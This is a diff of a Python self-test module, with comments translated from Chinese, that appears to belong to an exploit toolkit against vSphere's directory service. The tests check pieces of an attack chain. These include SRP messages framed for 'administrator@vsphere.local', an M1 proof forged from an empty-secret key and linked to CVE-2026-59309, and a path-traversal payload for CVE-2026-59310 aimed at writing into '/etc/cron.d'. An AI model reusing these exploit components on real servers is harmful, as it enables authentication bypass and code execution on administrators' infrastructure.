@@ -1,4 +1,4 @@
-"""离线自检：AES 向量 / BER / SRP 缓冲与安全层 / 载荷构造。无需网络。"""
+"""Offline self-test for AES vectors, BER, SRP buffers/security layer, and payload construction."""
 import secrets
 import struct
 
@@ -14,7 +14,7 @@ def run(verbose=True):
     ok = True
     out = (lambda s: print(s)) if verbose else (lambda s: None)
 
-    # AES-128 FIPS-197 向量
+    # AES-128 FIPS-197 vector
     key = bytes(range(16))
     pt = bytes.fromhex("00112233445566778899aabbccddeeff")
     want = bytes.fromhex("69c4e0d86a7b0430d8cdb78070b4c55a")
@@ -22,7 +22,7 @@ def run(verbose=True):
     out("AES-128 FIPS-197      : %s" % ("OK" if got == want else "FAIL " + got.hex()))
     ok &= got == want
 
-    # OFB 对称性
+    # OFB symmetry
     iv = secrets.token_bytes(16)
     data = b"hello SRP security layer, arbitrary length!"
     dec = AES128OFB(key, iv).crypt(AES128OFB(key, iv).crypt(data))
@@ -35,7 +35,7 @@ def run(verbose=True):
     out("BER SearchRequest      : %s" % ("OK" if tag == 0x63 else "FAIL"))
     ok &= tag == 0x63
 
-    # SRP 缓冲
+    # SRP buffers
     payload = (srp_s(b"administrator@vsphere.local") +
                srp_s(b"administrator@vsphere.local") + srp_s(b"") + srp_os(b""))
     framed = srp_frame(payload)
@@ -43,7 +43,7 @@ def run(verbose=True):
     out("SRP buffer framing    : %s" % ("OK" if good else "FAIL"))
     ok &= good
 
-    # 选项协商
+    # Option negotiation
     L = ("mda=SHA-1,replay_detection,integrity=HMAC-SHA-1,confidentiality=AES,"
          "mandatory=confidentiality,mandatory=integrity,mandatory=replay_detection")
     so = parse_server_options(L)
@@ -52,12 +52,12 @@ def run(verbose=True):
     out("SRP options negotiate  : %s  (%s)" % ("OK" if good else "FAIL", opts))
     ok &= good
 
-    # K 常量
+    # K constant
     good = SHA1_EMPTY.hex() == "da39a3ee5e6b4b0d3255bfef95601890afd80709"
     out("K = SHA1(\"\")           : %s" % ("OK" if good else "FAIL"))
     ok &= good
 
-    # M1 确定性（CVE-2026-59309 输入全公开）
+    # M1 determinism; CVE-2026-59309 inputs are public
     import hashlib
     N = int("EEAF0AB9ADB38DD69C33F80AFA8FC5E86072618775FF3C0B9EA2314C9C256576D674DF7"
             "496EA81D3383B4813D692C6E0E0D5D8E250B98BE48E495C1D6089DAD15DC7D7B46154D6"
@@ -72,18 +72,18 @@ def run(verbose=True):
                       hashlib.sha1(L.encode()).digest()).digest()
     out("SRP M1 construct      : OK (%s…)" % m1.hex()[:16])
 
-    # SRP 安全层双端互通（AES+HMAC+replay）：A=客户端方向，B=服务端方向
+    # Bidirectional SRP security layer using AES, HMAC, and replay protection
     cIV, sIV = secrets.token_bytes(16), secrets.token_bytes(16)
-    A = SRPLayer(SHA1_EMPTY, cIV, sIV, True, True, True)   # 客户端: enc sIV / dec cIV
-    B = SRPLayer(SHA1_EMPTY, sIV, cIV, True, True, True)   # 服务端: enc cIV / dec sIV
+    A = SRPLayer(SHA1_EMPTY, cIV, sIV, True, True, True)   # Client: encrypt with sIV, decrypt with cIV
+    B = SRPLayer(SHA1_EMPTY, sIV, cIV, True, True, True)   # Server: encrypt with cIV, decrypt with sIV
     pdu = op_search("dc=vsphere,dc=local", scope=0)
-    back1 = B.unwrap(A.wrap(pdu)[4:])      # 客户端→服务端
-    back2 = A.unwrap(B.wrap(pdu)[4:])      # 服务端→客户端
+    back1 = B.unwrap(A.wrap(pdu)[4:])      # Client to server
+    back2 = A.unwrap(B.wrap(pdu)[4:])      # Server to client
     good = back1 == pdu and back2 == pdu
     out("SRP layer both-ways   : %s" % ("OK" if good else "FAIL"))
     ok &= good
 
-    # 59310 载荷
+    # 59310 payload
     app = traversal_app("etc/cron.d/x")
     good = app.startswith("rsyslog/") and "../" in app
     out("59310 app vector      : %s  (%s)" % ("OK" if good else "FAIL", app))
